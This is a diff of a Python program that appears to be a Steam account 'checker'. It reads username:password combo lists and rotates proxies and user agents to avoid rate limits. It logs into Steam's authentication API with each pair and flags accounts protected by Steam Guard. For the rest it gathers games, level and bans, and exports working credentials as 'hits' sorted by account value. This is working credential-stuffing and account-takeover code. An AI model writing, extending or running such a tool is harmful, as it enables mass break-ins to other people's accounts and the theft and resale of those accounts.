-                if online_retries < MAX_ONLINE_RETRIES:
-                    online_retries += 1
-                    if on_progress:
-                        on_progress(f"Proxy active, retry {online_retries}/{MAX_ONLINE_RETRIES}...")
-                    time.sleep(RETRY_DELAY_SECONDS)
-                    continue
-                return "UNBANNED", f"Account is currently online on {label} (not banned).", proto, meta
-            if tag == "THROTTLE":
-                if throttle_retries < 2:
-                    throttle_retries += 1
-                    time.sleep(RETRY_DELAY_SECONDS + 1)
-                    continue
-                return "KICKED", detail, proto, meta
-            return tag, detail, proto, meta
-    return last_tag, last_detail, protocols[-1], meta
-
-
-def parse_tokens_from_text(raw_text):
+    s = (raw_input or "").strip()
+    if not s:
+        return "invalid", ""
+
+    m_id = STEAMID64_RE.match(s)
+    if m_id:
+        return "steamid64", m_id.group(1)
+
+    m_prof = PROFILE_URL_RE.search(s)
+    if m_prof:
+        return "steamid64", m_prof.group(1)
+
+    m_van = VANITY_URL_RE.search(s)
+    if m_van:
+        return "vanity", m_van.group(1)
+
+    if "://" not in s and ":" in s:
+        user_part, pass_part = s.split(":", 1)
+        user_part = user_part.strip()
+        pass_part = pass_part.strip()
+        if user_part and pass_part:
+            if STEAMID64_RE.match(user_part):
+                return "steamid64", user_part
+            if PLAIN_VANITY_RE.match(user_part):
+                return "vanity", user_part
+        return "invalid", ""
+
+    if "://" not in s and "/" not in s and PLAIN_VANITY_RE.match(s):
+        return "vanity", s
+
+    return "invalid", ""
+
+
+def parse_bulk_steam_inputs(raw_text):
     seen = set()
     out = []
     for line in (raw_text or "").splitlines():
@@ -1345,14 +565,1657 @@ def parse_tokens_from_text(raw_text):
     return out
 
 
-# ===================== GLASSMORPHISM FLET APPLICATION =====================
+def _visibility_label(code):
+    return {1: "Private", 2: "Friends Only", 3: "Public"}.get(code, "Unknown")
+
+
+def _extract_steamid_from_html(html_body):
+    m = re.search(r'"steamid"\s*:\s*"(7656119[0-9]{10})"', html_body or "")
+    return m.group(1) if m else None
+
+
+def resolve_vanity(vanity, api_key=""):
+    key = (api_key or "").strip()
+    if key:
+        qs = urllib.parse.urlencode({"key": key, "vanityurl": vanity})
+        status, body = _http_request(f"{STEAM_RESOLVE_VANITY_URL}?{qs}")
+        if status == 200:
+            try:
+                resp = json.loads(body).get("response", {})
+                if resp.get("success") == 1 and resp.get("steamid"):
+                    return str(resp["steamid"])
+                raise SteamAPIError("Account not found on Steam.")
+            except ValueError:
+                pass
+
+    url_xml = STEAM_COMMUNITY_VANITY_XML.format(vanity=urllib.parse.quote(vanity))
+    status, body = _http_request(url_xml)
+    if status == 200:
+        try:
+            root = ET.fromstring(body)
+            err_el = root.find("error")
+            if err_el is not None and err_el.text:
+                raise SteamAPIError(err_el.text.strip())
+            sid_el = root.find("steamID64")
+            if sid_el is not None and sid_el.text and STEAMID64_RE.match(sid_el.text.strip()):
+                return sid_el.text.strip()
+        except ET.ParseError:
+            pass
+
+    url_html = STEAM_COMMUNITY_VANITY_HTML.format(vanity=urllib.parse.quote(vanity))
+    status_h, body_h = _http_request(url_html)
+    if status_h == 200:
+        if "The specified profile could not be found" in body_h:
+            raise SteamAPIError("Account not found on Steam.")
+        sid = _extract_steamid_from_html(body_h)
+        if sid:
+            return sid
+
+    if status == 429 or status_h == 429:
+        raise SteamAPIError("Steam temporarily rate-limited this IP (HTTP 429). Wait 15s or use SteamID64.")
+    raise SteamAPIError("Account not found or unavailable.")
+
+
+def fetch_profile(steamid64, api_key=""):
+    key = (api_key or "").strip()
+    if key:
+        qs = urllib.parse.urlencode({"key": key, "steamids": steamid64})
+        status, body = _http_request(f"{STEAM_PLAYER_SUMMARIES_URL}?{qs}")
+        if status == 200:
+            try:
+                players = json.loads(body).get("response", {}).get("players", [])
+                if not players:
+                    raise SteamAPIError("Account does not exist.")
+                p = players[0]
+                return {
+                    "working": True,
+                    "steamid64": str(p.get("steamid", steamid64)),
+                    "persona_name": p.get("personaname") or "Unknown",
+                    "profile_url": p.get("profileurl") or f"https://steamcommunity.com/profiles/{steamid64}/",
+                    "avatar": p.get("avatarfull") or p.get("avatarmedium") or "",
+                    "visibility": _visibility_label(p.get("communityvisibilitystate")),
+                    "country": (p.get("loccountrycode") or "N/A").upper(),
+                }
+            except ValueError:
+                pass
+
+    url_xml = STEAM_COMMUNITY_PROFILE_XML.format(steamid=steamid64)
+    status, body = _http_request(url_xml)
+    if status == 200:
+        try:
+            root = ET.fromstring(body)
+            err_el = root.find("error")
+            if err_el is not None and err_el.text:
+                raise SteamAPIError(err_el.text.strip())
+            sid_el = root.find("steamID64")
+            if sid_el is not None and sid_el.text:
+                name_el = root.find("steamID")
+                vis_el = root.find("privacyState")
+                av_el = root.find("avatarFull")
+                vis_raw = (vis_el.text or "").strip().lower() if vis_el is not None else ""
+                vis_map = {"public": "Public", "private": "Private", "friendsonly": "Friends Only"}
+                return {
+                    "working": True,
+                    "steamid64": sid_el.text.strip(),
+                    "persona_name": (name_el.text or "Unknown").strip() if name_el is not None else "Unknown",
+                    "profile_url": f"https://steamcommunity.com/profiles/{sid_el.text.strip()}/",
+                    "avatar": (av_el.text or "").strip() if av_el is not None else "",
+                    "visibility": vis_map.get(vis_raw, "Unknown"),
+                    "country": "N/A",
+                }
+        except ET.ParseError:
+            pass
+
+    url_html = STEAM_COMMUNITY_PROFILE_HTML.format(steamid=steamid64)
+    status_h, body_h = _http_request(url_html)
+    if status_h == 200:
+        if "The specified profile could not be found" in body_h:
+            raise SteamAPIError("Account does not exist.")
+        m_title = re.search(r"<title>Steam Community :: ([^<]+)</title>", body_h)
+        pname = m_title.group(1).strip() if m_title else f"Steam User {steamid64[-6:]}"
+        vis = "Private" if "This profile is private" in body_h else "Public"
+        return {
+            "working": True,
+            "steamid64": steamid64,
+            "persona_name": pname,
+            "profile_url": url_html,
+            "avatar": "",
+            "visibility": vis,
+            "country": "N/A",
+        }
+
+    raise SteamAPIError(f"Profile unavailable (HTTP {status}).")
+
+
+def fetch_owned_games(steamid64, api_key=""):
+    key = (api_key or "").strip()
+    if key:
+        qs = urllib.parse.urlencode({
+            "key": key,
+            "steamid": steamid64,
+            "include_appinfo": 1,
+            "include_played_free_games": 1,
+        })
+        status, body = _http_request(f"{STEAM_OWNED_GAMES_URL}?{qs}")
+        if status == 200:
+            try:
+                resp = json.loads(body).get("response", {})
+                games = resp.get("games")
+                if isinstance(games, list):
+                    games_sorted = sorted(games, key=lambda g: g.get("playtime_forever", 0), reverse=True)
+                    games_list = [
+                        {
+                            "appid": int(g.get("appid", 0) or 0),
+                            "name": str(g.get("name", f"App {g.get('appid', '?')}")),
+                            "playtime": int(g.get("playtime_forever", 0) or 0),
+                        }
+                        for g in games_sorted
+                    ]
+                    names = [
+                        f"{'⭐ ' if g['appid'] in NOTABLE_GAMES else ''}{g['name']}"
+                        + (f" ({format_playtime(g['playtime'])})" if g["playtime"] > 0 else "")
+                        for g in games_list
+                    ]
+                    return {
+                        "public": True,
+                        "count": int(resp.get("game_count", len(names))),
+                        "names": names,
+                        "games_list": games_list,
+                        "notable": _extract_notable_games(games_list),
+                        "note": f"{len(names)} games found via Steam API",
+                    }
+                return {"public": False, "count": 0, "names": [], "note": "Game library is Private / Hidden"}
+            except ValueError:
+                pass
+
+    url_xml = STEAM_COMMUNITY_GAMES_XML.format(steamid=steamid64)
+    status, body = _http_request(url_xml)
+    if status == 200:
+        try:
+            root = ET.fromstring(body)
+            err_el = root.find("error")
+            if err_el is not None and err_el.text:
+                return {"public": False, "count": 0, "names": [], "note": err_el.text.strip()}
+            games_el = root.find("games")
+            if games_el is None:
+                return {"public": False, "count": 0, "names": [], "note": "Game library is Private / Hidden"}
+            games_list = []
+            for g in games_el.findall("game"):
+                n_el = g.find("name")
+                id_el = g.find("appID")
+                hr_el = g.find("hoursOnRecord")
+                if n_el is not None and n_el.text:
+                    aid = int(id_el.text.strip()) if (id_el is not None and id_el.text and id_el.text.strip().isdigit()) else 0
+                    mins = 0
+                    if hr_el is not None and hr_el.text:
+                        try:
+                            mins = int(round(float(hr_el.text.strip().replace(",", "")) * 60))
+                        except ValueError:
+                            mins = 0
+                    games_list.append({"appid": aid, "name": n_el.text.strip(), "playtime": mins})
+            games_list.sort(key=lambda x: x["playtime"], reverse=True)
+            names = [
+                f"{'⭐ ' if g['appid'] in NOTABLE_GAMES else ''}{g['name']}"
+                + (f" ({format_playtime(g['playtime'])})" if g["playtime"] > 0 else "")
+                for g in games_list
+            ]
+            return {
+                "public": True,
+                "count": len(games_list),
+                "names": names,
+                "games_list": games_list,
+                "notable": _extract_notable_games(games_list),
+                "note": f"{len(games_list)} games found (Public Library)" if games_list else "0 public games",
+            }
+        except ET.ParseError:
+            pass
+
+    if status == 429:
+        return {"public": False, "count": 0, "names": [], "note": "Games list rate-limited (HTTP 429)"}
+    return {"public": False, "count": 0, "names": [], "note": "Game library Private or Unavailable"}
+
+
+
+# ===================== RSA, PROXY ROTATOR & STEAM AUTH ENGINE (FIXED) =====================
+_PROXY_LOCK = threading.Lock()
+
+
+def format_playtime(minutes):
+    try:
+        m = int(minutes or 0)
+    except (TypeError, ValueError):
+        return "Never played"
+    if m <= 0:
+        return "Never played"
+    if m < 60:
+        return f"{m}m"
+    hours = m // 60
+    mins = m % 60
+    if hours >= 1000:
+        return f"{hours:,}h"
+    return f"{hours}h {mins}m"
+
+
+def _rsa_encrypt(password: str, mod_hex: str, exp_hex: str) -> str:
+    mod = int(mod_hex, 16)
+    exp = int(exp_hex, 16)
+    key_len = (mod.bit_length() + 7) // 8
+    msg = password.encode("utf-8")
+    if len(msg) > key_len - 11:
+        raise ValueError("Password too long for RSA key size")
+    pad_len = key_len - len(msg) - 3
+    ps = bytearray()
+    while len(ps) < pad_len:
+        ps.extend(b for b in os.urandom(pad_len * 2) if b != 0)
+    ps = bytes(ps[:pad_len])
+    em = b"\x00\x02" + ps + b"\x00" + msg
+    c = pow(int.from_bytes(em, "big"), exp, mod)
+    return base64.b64encode(c.to_bytes(key_len, "big")).decode("ascii")
+
+
+def normalize_proxy_url(raw: str) -> str:
+    s = (raw or "").strip()
+    if not s:
+        return ""
+    if "://" not in s:
+        parts = s.split(":")
+        if len(parts) == 4:
+            return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+        return "http://" + s
+    return s
+
+
+def mask_proxy_url(proxy_url: str) -> str:
+    if not proxy_url:
+        return "Direct (no proxy)"
+    return re.sub(r"(://[^:]+):([^@]+)@", r"\1:***@", proxy_url)
+
+
+class ProxyRotator:
+    def __init__(self, proxies=None):
+        clean = [normalize_proxy_url(p) for p in (proxies or []) if (p or "").strip()]
+        self._cycle = itertools.cycle(clean) if clean else itertools.cycle([None])
+        self.count = len(clean)
+
+    def next(self):
+        with _PROXY_LOCK:
+            return next(self._cycle)
+
+
+def _make_auth_opener(proxy_url=None):
+    jar = CookieJar()
+    handlers = [
+        urllib.request.HTTPCookieProcessor(jar),
+        urllib.request.HTTPSHandler(context=SSL_CONTEXT),
+    ]
+    if proxy_url:
+        handlers.append(urllib.request.ProxyHandler({"http": proxy_url, "https": proxy_url}))
+    return urllib.request.build_opener(*handlers)
+
+
+def _auth_headers():
+    return {
+        "User-Agent": _next_user_agent(),
+        "Accept": "application/json, text/javascript, */*; q=0.01",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Origin": "https://store.steampowered.com",
+        "Referer": "https://store.steampowered.com/login/",
+    }
+
+
+def _auth_post_form(opener, url: str, form: dict, timeout: int = 20):
+    data = urllib.parse.urlencode(form).encode("utf-8")
+    req = urllib.request.Request(url, data=data, headers=_auth_headers())
+    req.add_header("Content-Type", "application/x-www-form-urlencoded")
+    try:
+        with opener.open(req, timeout=timeout) as r:
+            eres_hdr = int(r.headers.get("X-eresult", 0) or 0)
+            body = json.loads(r.read().decode("utf-8", errors="replace") or "{}")
+            return r.status, body, eres_hdr
+    except urllib.error.HTTPError as e:
+        eres_hdr = int((e.headers.get("X-eresult", 0) if e.headers else 0) or 0)
+        try:
+            body = json.loads(e.read().decode("utf-8", errors="replace") or "{}")
+        except Exception:
+            body = {}
+        return e.code, body, eres_hdr
+    except Exception as exc:
+        return 0, {"_exc": str(exc)}, 0
+
+
+def _auth_get_json(opener, url: str, params: dict, timeout: int = 20):
+    full = url + "?" + urllib.parse.urlencode(params)
+    req = urllib.request.Request(full, headers=_auth_headers())
+    try:
+        with opener.open(req, timeout=timeout) as r:
+            eres_hdr = int(r.headers.get("X-eresult", 0) or 0)
+            body = json.loads(r.read().decode("utf-8", errors="replace") or "{}")
+            return r.status, body, eres_hdr
+    except urllib.error.HTTPError as e:
+        eres_hdr = int((e.headers.get("X-eresult", 0) if e.headers else 0) or 0)
+        try:
+            body = json.loads(e.read().decode("utf-8", errors="replace") or "{}")
+        except Exception:
+            body = {}
+        return e.code, body, eres_hdr
+    except Exception as exc:
+        return 0, {"_exc": str(exc)}, 0
+
+
+def _extract_notable_games(games_list):
+    found = []
+    by_id = {g["appid"]: g for g in games_list}
+    for appid, name in NOTABLE_GAMES.items():
+        if appid in by_id:
+            found.append({"appid": appid, "name": name, "playtime": by_id[appid].get("playtime", 0)})
+    found.sort(key=lambda x: x["playtime"], reverse=True)
+    return found
+
+
+def fetch_steam_level(steamid64, api_key="", access_token="", opener=None, timeout=TIMEOUT_SECONDS):
+    params = {"steamid": steamid64}
+    if access_token:
+        params["access_token"] = access_token
+    elif (api_key or "").strip():
+        params["key"] = api_key.strip()
+    else:
+        return -1
+    try:
+        if opener is not None:
+            s, r, _ = _auth_get_json(opener, STEAM_LEVEL_URL, params, timeout=timeout)
+            if s == 200:
+                return int((r.get("response") or {}).get("player_level", -1))
+        else:
+            qs = urllib.parse.urlencode(params)
+            s, body = _http_request(f"{STEAM_LEVEL_URL}?{qs}", retries=2)
+            if s == 200:
+                return int((json.loads(body).get("response") or {}).get("player_level", -1))
+    except Exception:
+        pass
+    return -1
+
+
+def _extract_country_from_location(loc_text):
+    s = (loc_text or "").strip()
+    if not s:
+        return ""
+    parts = [p.strip() for p in s.split(",") if p.strip()]
+    return parts[-1] if parts else s
+
+
+def fetch_profile_xml_and_html_meta(steamid64, opener=None, timeout=TIMEOUT_SECONDS):
+    """Keyless fallback that extracts VAC bans, Game bans, Trade ban, Limited status, Country,
+    Visibility, Persona Name, and Avatar from Steam Community XML & HTML profile pages."""
+    meta = {
+        "persona_name": "",
+        "avatar": "",
+        "visibility": "",
+        "country": "",
+        "vac_bans": -1,
+        "game_bans": -1,
+        "trade_ban": "",
+        "limited": "",
+    }
+    if not steamid64:
+        return meta
+
+    def _fetch_text(url):
+        if opener is not None:
+            try:
+                req = urllib.request.Request(url, headers=_auth_headers())
+                with opener.open(req, timeout=timeout) as r:
+                    return r.status, r.read().decode("utf-8", errors="replace")
+            except Exception:
+                return 0, ""
+        try:
+            return _http_request(url, retries=2)
+        except Exception:
+            return 0, ""
+
+    # 1) XML profile (reliable for vacBanned, tradeBanState, isLimitedAccount, location, avatar)
+    xml_url = STEAM_COMMUNITY_PROFILE_XML.format(steamid=steamid64)
+    st_x, body_x = _fetch_text(xml_url)
+    if st_x == 200 and body_x:
+        try:
+            root = ET.fromstring(body_x)
+            if root.find("error") is None:
+                name_el = root.find("steamID")
+                av_el = root.find("avatarFull")
+                vis_el = root.find("privacyState")
+                vac_el = root.find("vacBanned")
+                trd_el = root.find("tradeBanState")
+                lim_el = root.find("isLimitedAccount")
+                loc_el = root.find("location")
+
+                if name_el is not None and name_el.text:
+                    meta["persona_name"] = name_el.text.strip()
+                if av_el is not None and av_el.text:
+                    meta["avatar"] = av_el.text.strip()
+                if vis_el is not None and vis_el.text:
+                    vis_map = {"public": "Public", "private": "Private", "friendsonly": "Friends Only"}
+                    meta["visibility"] = vis_map.get(vis_el.text.strip().lower(), vis_el.text.strip().title())
+                if vac_el is not None and vac_el.text is not None:
+                    vtxt = vac_el.text.strip()
+                    if vtxt.isdigit():
+                        meta["vac_bans"] = int(vtxt)
+                if trd_el is not None and trd_el.text:
+                    tval = trd_el.text.strip()
+                    meta["trade_ban"] = "No" if tval.lower() in ("none", "0", "false", "") else f"Yes ({tval})"
+                if lim_el is not None and lim_el.text is not None:
+                    ltxt = lim_el.text.strip()
+                    if ltxt in ("0", "1"):
+                        meta["limited"] = "Yes" if ltxt == "1" else "No"
+                if loc_el is not None and loc_el.text:
+                    c = _extract_country_from_location(loc_el.text)
+                    if c:
+                        meta["country"] = c
+        except ET.ParseError:
+            pass
+
+    # 2) HTML profile (gets exact VAC/game ban counts & country flag if XML didn't have country)
+    need_html = (meta["vac_bans"] != 0) or (meta["game_bans"] < 0) or (not meta["country"])
+    if need_html:
+        html_url = STEAM_COMMUNITY_PROFILE_HTML.format(steamid=steamid64)
+        st_h, body_h = _fetch_text(html_url)
+        if st_h == 200 and body_h and "The specified profile could not be found" not in body_h:
+            m_vac = re.search(r"(\d+)\s+VAC\s+ban", body_h, re.I)
+            if m_vac:
+                meta["vac_bans"] = int(m_vac.group(1))
+            elif meta["vac_bans"] < 0:
+                meta["vac_bans"] = 0
+
+            m_gb = re.search(r"(\d+)\s+game\s+ban", body_h, re.I)
+            if m_gb:
+                meta["game_bans"] = int(m_gb.group(1))
+            else:
+                meta["game_bans"] = 0
+
+            if not meta["trade_ban"]:
+                meta["trade_ban"] = "Yes" if "currently trade banned" in body_h.lower() else "No"
+
+            if not meta["country"]:
+                m_flag = re.search(r"countryflags/([a-z]{2})\.gif", body_h, re.I)
+                if m_flag:
+                    meta["country"] = m_flag.group(1).upper()
+
+    # Default game_bans to 0 if XML succeeded cleanly
+    if meta["game_bans"] < 0 and meta["vac_bans"] >= 0:
+        meta["game_bans"] = 0
+    if not meta["trade_ban"] and meta["vac_bans"] >= 0:
+        meta["trade_ban"] = "No"
+    if not meta["country"]:
+        meta["country"] = "Not Set"
+
+    return meta
+
+
+def fetch_player_bans(steamid64, api_key="", access_token="", opener=None, timeout=TIMEOUT_SECONDS, xml_meta=None):
+    attempts = []
+    if (api_key or "").strip():
+        attempts.append({"key": api_key.strip(), "steamids": steamid64})
+    if access_token:
+        attempts.append({"access_token": access_token, "steamids": steamid64})
+    for params in attempts:
+        try:
+            if opener is not None:
+                s, r, _ = _auth_get_json(opener, STEAM_BANS_URL, params, timeout=timeout)
+                if s == 200:
+                    players = (r.get("response") or {}).get("players") or []
+                    if players:
+                        b = players[0]
+                        return {
+                            "vac_bans": int(b.get("NumberOfVACBans", 0)),
+                            "trade_ban": "Yes" if b.get("EconomyBan", "none") != "none" else "No",
+                            "game_bans": int(b.get("NumberOfGameBans", 0)),
+                        }
+            else:
+                qs = urllib.parse.urlencode(params)
+                s, body = _http_request(f"{STEAM_BANS_URL}?{qs}", retries=2)
+                if s == 200:
+                    players = (json.loads(body).get("response") or {}).get("players") or []
+                    if players:
+                        b = players[0]
+                        return {
+                            "vac_bans": int(b.get("NumberOfVACBans", 0)),
+                            "trade_ban": "Yes" if b.get("EconomyBan", "none") != "none" else "No",
+                            "game_bans": int(b.get("NumberOfGameBans", 0)),
+                        }
+        except Exception:
+            pass
+
+    meta = xml_meta if isinstance(xml_meta, dict) else fetch_profile_xml_and_html_meta(steamid64, opener=opener, timeout=timeout)
+    return {
+        "vac_bans": meta["vac_bans"] if meta.get("vac_bans", -1) >= 0 else 0,
+        "trade_ban": meta.get("trade_ban") or "No",
+        "game_bans": meta["game_bans"] if meta.get("game_bans", -1) >= 0 else 0,
+    }
+
+
+def parse_combo_credentials(raw_input):
+    s = (raw_input or "").strip()
+    if not s or "://" in s or ":" not in s:
+        return None
+    u, p = s.split(":", 1)
+    u, p = u.strip(), p.strip()
+    if u and p:
+        return u, p
+    return None
+
+
+def check_steam_credentials(username: str, password: str, proxy_url=None, api_key="", timeout: int = 20, level_threshold: int = 10, paid_threshold: int = 10):
+    """Full Steam Auth credential check (from mycode.py, with X-eresult & access_token bugs fixed)."""
+    opener = _make_auth_opener(proxy_url)
+
+    # Step 1: Seed session cookie
+    try:
+        req = urllib.request.Request(STEAM_LOGIN_PAGE, headers=_auth_headers())
+        opener.open(req, timeout=timeout).close()
+    except Exception:
+        pass
+
+    # Step 2: Get RSA public key
+    s, r, _ = _auth_get_json(opener, STEAM_RSA_URL, {"account_name": username}, timeout=timeout)
+    rsa = r.get("response") or {}
+    if s != 200 or not rsa.get("publickey_mod"):
+        exc_msg = r.get("_exc")
+        raise SteamAPIError(f"RSA key failed: {exc_msg or f'HTTP {s}'}")
+
+    # Step 3: Encrypt password (pure Python RSA PKCS#1 v1.5)
+    try:
+        enc_pass = _rsa_encrypt(password, rsa["publickey_mod"], rsa["publickey_exp"])
+    except Exception as exc:
+        raise SteamAPIError(f"RSA encrypt error: {exc}")
+
+    # Step 4: BeginAuthSessionViaCredentials (check BOTH X-eresult header & JSON response)
+    s, r, eres_hdr = _auth_post_form(
+        opener,
+        STEAM_BEGIN_AUTH_URL,
+        {
+            "account_name": username,
+            "encrypted_password": enc_pass,
+            "encryption_timestamp": rsa["timestamp"],
+            "remember_login": "true",
+            "persistence": "1",
+            "website_id": "Store",
+        },
+        timeout=timeout,
+    )
+    resp = r.get("response") or {}
+    eresult = int(resp.get("eresult", 0) or eres_hdr or 0)
+
+    if eresult in (ERESULT_INVALID_PW, ERESULT_ACCOUNT_404) or s == 401:
+        raise SteamAPIError("BAD: Invalid password or account not found.")
+    if eresult == ERESULT_RATE_LIMIT or s == 429:
+        raise SteamAPIError("Rate-limited by Steam (EResult 84 / HTTP 429). Try a proxy or wait.")
+    if s == 200 and not resp:
+        raise SteamAPIError("BAD: Invalid credentials.")
+    if not resp.get("client_id"):
+        reason = resp.get("error_message") or r.get("_exc") or f"BeginAuth HTTP {s} (EResult {eresult})"
+        raise SteamAPIError(reason)
+
+    steamid = str(resp.get("steamid", ""))
+    client_id = str(resp.get("client_id", ""))
+    request_id = resp.get("request_id", "")
+
+    # Detect Steam Guard
+    confirmations = resp.get("allowed_confirmations") or []
+    guard_types = {int(c.get("confirmation_type", 0)) for c in confirmations}
+    has_guard = bool(guard_types - GUARD_NONE_TYPES)
+    if GUARD_DEVICE in guard_types or GUARD_DEVICE_CONF in guard_types:
+        guard_label = "Mobile"
+    elif GUARD_EMAIL in guard_types:
+        guard_label = "Email"
+    else:
+        guard_label = "None"
+
+    if has_guard:
+        # Guard hit: credentials valid, 2FA active — enrich with public XML/HTML metadata
+        gmeta = fetch_profile_xml_and_html_meta(steamid, opener=opener, timeout=timeout) if steamid else {}
+        g_country = gmeta.get("country") or "Not Set"
+        g_vac = gmeta["vac_bans"] if gmeta.get("vac_bans", -1) >= 0 else 0
+        g_gbans = gmeta["game_bans"] if gmeta.get("game_bans", -1) >= 0 else 0
+        g_trade = gmeta.get("trade_ban") or "No"
+        g_lim = gmeta.get("limited") or "N/A"
+        g_vis = gmeta.get("visibility") or f"Guard ({guard_label})"
+        return {
+            "working": True,
+            "auth_mode": True,
+            "username": username,
+            "password": password,
+            "steamid64": steamid,
+            "persona_name": gmeta.get("persona_name") or username,
+            "profile_url": f"https://steamcommunity.com/profiles/{steamid}/" if steamid else "",
+            "avatar": gmeta.get("avatar") or "",
+            "visibility": g_vis,
+            "guard": guard_label,
+            "country": g_country,
+            "level": -1,
+            "vac_bans": g_vac,
+            "trade_ban": g_trade,
+            "game_bans": g_gbans,
+            "limited": g_lim,
+            "has_value": False,
+            "games_public": False,
+            "games_count": 0,
+            "games_list": [],
+            "games_names": [],
+            "notable_games": [],
+            "stats": classify_games_library([], live_lookup=False),
+            "classification": compute_account_classification(-1, 0, level_threshold, paid_threshold),
+            "community_status": "Good Standing",
+            "games_note": f"Steam Guard ({guard_label}) active — valid credentials, 2FA locked",
+            "plan": (
+                f"Guard = {guard_label} | Country = {g_country} | Level = N/A | "
+                f"Games = N/A | VACBans = {g_vac} | Tradeban = {g_trade} | Limited = {g_lim}"
+            ),
+            "checked_at": time.strftime("%d %b %Y • %I:%M %p"),
+        }
+
+    # Step 5: Poll for access_token
+    access_token = None
+    for attempt in range(AUTH_MAX_POLL):
+        ps, pr_raw, _ = _auth_post_form(
+            opener,
+            STEAM_POLL_AUTH_URL,
+            {"client_id": client_id, "request_id": request_id},
+            timeout=timeout,
+        )
+        pr = pr_raw.get("response") or {}
+        if pr.get("access_token"):
+            access_token = pr["access_token"]
+            break
+        if attempt < AUTH_MAX_POLL - 1:
+            time.sleep(AUTH_POLL_DELAY)
+
+    if not access_token:
+        raise SteamAPIError("Poll failed: no access_token returned.")
+
+    # Step 6: Owned Games (authenticated)
+    gs, gr, _ = _auth_get_json(
+        opener,
+        STEAM_OWNED_GAMES_URL,
+        {
+            "access_token": access_token,
+            "steamid": steamid,
+            "include_appinfo": "true",
+            "include_played_free_games": "false",
+        },
+        timeout=timeout,
+    )
+    games_list = []
+    game_count = 0
+    if gs == 200:
+        gresp = gr.get("response") or {}
+        game_count = int(gresp.get("game_count", 0) or 0)
+        for g in gresp.get("games") or []:
+            games_list.append({
+                "appid": int(g.get("appid", 0) or 0),
+                "name": str(g.get("name", f"AppID {g.get('appid', '?')}")),
+                "playtime": int(g.get("playtime_forever", 0) or 0),
+            })
+        games_list.sort(key=lambda x: x["playtime"], reverse=True)
+        if game_count == 0 and games_list:
+            game_count = len(games_list)
+
+    # Step 7: Steam Level
+    level = fetch_steam_level(steamid, api_key=api_key, access_token=access_token, opener=opener, timeout=timeout)
+
+    # Step 8: Player Summary (API key / access_token + XML/HTML metadata fallback)
+    summary = {}
+    for sparams in (
+        ([{"key": api_key.strip(), "steamids": steamid}] if (api_key or "").strip() else [])
+        + [{"access_token": access_token, "steamids": steamid}]
+    ):
+        ss, sr, _ = _auth_get_json(opener, STEAM_PLAYER_SUMMARIES_URL, sparams, timeout=timeout)
+        if ss == 200:
+            players = (sr.get("response") or {}).get("players") or []
+            if players:
+                summary = players[0]
+                break
+
+    xml_meta = fetch_profile_xml_and_html_meta(steamid, opener=opener, timeout=timeout) if steamid else {}
+
+    avatar_url = summary.get("avatarfull") or summary.get("avatarmedium") or xml_meta.get("avatar") or ""
+    persona = summary.get("personaname") or xml_meta.get("persona_name") or username
+    country = (summary.get("loccountrycode") or "").upper() or xml_meta.get("country") or "Not Set"
+    vis = (
+        _visibility_label(summary.get("communityvisibilitystate"))
+        if summary
+        else (xml_meta.get("visibility") or "Public")
+    )
+
+    # Step 9: Player Bans (API + XML/HTML fallback — never stuck on N/A)
+    bans = fetch_player_bans(steamid, api_key=api_key, access_token=access_token, opener=opener, timeout=timeout, xml_meta=xml_meta)
+    vac_bans = bans["vac_bans"]
+    trade_ban = bans["trade_ban"]
+    limited = xml_meta.get("limited") or ("Yes" if (level == 0 and game_count == 0) else "No")
+    has_value = game_count > 0
+
+    notable = _extract_notable_games(games_list)
+    names_formatted = [
+        f"{'⭐ ' if g['appid'] in NOTABLE_GAMES else ''}{g['name']}"
+        + (f" ({format_playtime(g['playtime'])})" if g["playtime"] > 0 else "")
+        for g in games_list
+    ]
+
+    lvl_str = str(level) if level >= 0 else "N/A"
+    vac_str = str(vac_bans) if vac_bans >= 0 else "N/A"
+    plan = (
+        f"Guard = {guard_label} | Country = {country} | Level = {lvl_str} | "
+        f"Games = {game_count} | VACBans = {vac_str} | Tradeban = {trade_ban} | Limited = {limited}"
+    )
+
+    stats = classify_games_library(games_list, opener=opener, timeout=timeout, live_lookup=True)
+    classification = compute_account_classification(level, stats["paid_count"], level_threshold=level_threshold, paid_threshold=paid_threshold)
+    comm_status = "Restricted" if (bans.get("trade_ban", "").startswith("Yes") or bans.get("vac_bans", 0) > 0) else "Good Standing"
+
+    return {
+        "working": True,
+        "auth_mode": True,
+        "username": username,
+        "password": password,
+        "steamid64": steamid,
+        "persona_name": persona,
+        "profile_url": summary.get("profileurl") or f"https://steamcommunity.com/profiles/{steamid}/",
+        "avatar": avatar_url,
+        "visibility": vis,
+        "guard": guard_label,
+        "country": country,
+        "level": level,
+        "vac_bans": vac_bans,
+        "trade_ban": trade_ban,
+        "game_bans": bans["game_bans"],
+        "limited": limited,
+        "has_value": has_value,
+        "games_public": True,
+        "games_count": game_count,
+        "games_list": games_list,
+        "games_names": names_formatted,
+        "notable_games": notable,
+        "stats": stats,
+        "classification": classification,
+        "community_status": comm_status,
+        "games_note": f"{game_count} owned games (Auth Session)",
+        "plan": plan,
+        "checked_at": time.strftime("%d %b %Y • %I:%M %p"),
+    }
+
+
+def _hits_section_header(title: str, width: int = 50) -> str:
+    inner = f" {title} "
+    dashes = max(2, width - len(inner))
+    left = dashes // 2
+    right = dashes - left
+    return "-" * left + inner + "-" * right
+
+
+def build_hits_txt_export(results_list) -> str:
+    value_hits = [r for r in results_list if r.get("ok") and r.get("has_value")]
+    no_value_hits = [r for r in results_list if r.get("ok") and not r.get("has_value")]
+    if not value_hits and not no_value_hits:
+        return ""
+    out = []
+    out.append(_hits_section_header("No Value"))
+    if no_value_hits:
+        for i, r in enumerate(no_value_hits, 1):
+            cred = f"{r['username']}:{r['password']}" if r.get("username") and r.get("password") else f"{r['name']} ({r['sid']})"
+            out.append(f"{i}. {cred} | {r.get('plan', 'N/A')}")
+    else:
+        out.append("(none)")
+    out.append("")
+    out.append(_hits_section_header("Has Value"))
+    if value_hits:
+        for i, r in enumerate(value_hits, 1):
+            cred = f"{r['username']}:{r['password']}" if r.get("username") and r.get("password") else f"{r['name']} ({r['sid']})"
+            out.append(f"{i}. {cred} | {r.get('plan', 'N/A')}")
+            glist = r.get("games_list") or []
+            if glist:
+                out.append(f"   Games ({len(glist)} total):")
+                for j, g in enumerate(glist, 1):
+                    pt = format_playtime(g.get("playtime", 0))
+                    star = " ⭐" if g.get("appid") in NOTABLE_GAMES else ""
+                    out.append(f"     {j:3}. {g.get('name', '?')}{star}  [{pt}]")
+                out.append("")
+            elif r.get("names"):
